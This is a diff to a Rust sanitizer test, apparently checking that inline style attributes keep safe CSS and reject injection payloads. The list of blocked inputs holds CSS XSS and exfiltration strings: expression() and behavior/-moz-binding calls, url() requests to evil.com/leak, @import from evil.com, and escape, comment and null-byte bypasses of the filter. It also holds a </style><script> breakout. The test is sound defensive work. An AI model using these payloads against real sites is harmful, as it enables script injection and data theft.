@@ -806,7 +806,7 @@ async fn inline_style_attr_strict_css_sanitization_blocks_xss_exfil_and_bypasses
       r#"<div style="color: red; font-size: 14px; background-color: #fff"></div>"#, r#"<div style="color: red; font-size: 14px; background-color: #fff"></div>"#,
       r#"<div style="font-family: 'Inter', sans-serif; margin: 0 auto"></div>"#, r#"<div style="font-family: &#39;Inter&#39;, sans-serif; margin: 0 auto"></div>"#,
       r#"<div style="background: linear-gradient(90deg, red, blue); --gap: 8px"></div>"#, r#"<div style="background: linear-gradient(90deg, red, blue); --gap: 8px"></div>"#,
-      r#"<div style=""></div>"#, r#"<div style=""></div>"#,
+      r#"<div style="color: /* safe comment */ red; margin: 0"></div>"#, r#"<div style="color: /* safe comment */ red; margin: 0"></div>"#, r#"<div style=""></div>"#, r#"<div style=""></div>"#,
     ],
     &HashMap::new(),
     &ctx,
@@ -825,7 +825,8 @@ async fn inline_style_attr_strict_css_sanitization_blocks_xss_exfil_and_bypasses
     "width: expression(alert(1))", "behavior: url(evil.htc)", "-moz-binding: url(evil.xml#xss)", "color: javascript:alert(1)", "color: vbscript:msgbox(1)",
     "background: url(https://evil.com/leak?c=1)", "BACKGROUND: URL(https://evil.com/leak)", "background-image: image-set(url(x.png) 1x)", "background-image: -webkit-image-set('x.png' 1x)",
     "@import 'https://evil.com/a.css'", "@charset 'utf-7';", "background: data:image/svg+xml,<svg/>", r"background: \75 rl(https://evil.com)", r"width: \65 xpression(1)",
-    "background: u/**/rl(https://evil.com)", "width: ex/*x*/pression(1)", "color: red; /* unclosed comment", "color: red\0", "color: red</style><script>alert(1)</script>",
+    "background: u/**/rl(https://evil.com)", "width: ex/*x*/pression(1)", "color: red; /* unclosed comment", "color: red\0", "color: red\\\0", r"color: red\000000", "color: red; content: '<'",
+    "color: red</style><script>alert(1)</script>",
   ] {
     let p = props([("s", payload.into())]);
     assert_eq!(
